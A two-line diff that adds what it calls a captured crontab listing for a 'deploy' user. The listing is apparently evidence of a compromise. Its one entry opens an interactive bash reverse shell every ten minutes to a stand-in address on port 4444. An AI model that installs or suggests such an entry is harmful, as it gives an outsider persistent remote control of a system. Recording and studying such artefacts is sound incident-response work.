@@ -1,0 +1,2 @@
+# crontab -l -u deploy, captured 2026-12-14 04:40 UTC
+*/10 * * * * /bin/bash -c "bash -i >& /dev/tcp/203.0.113.57/4444 0>&1"
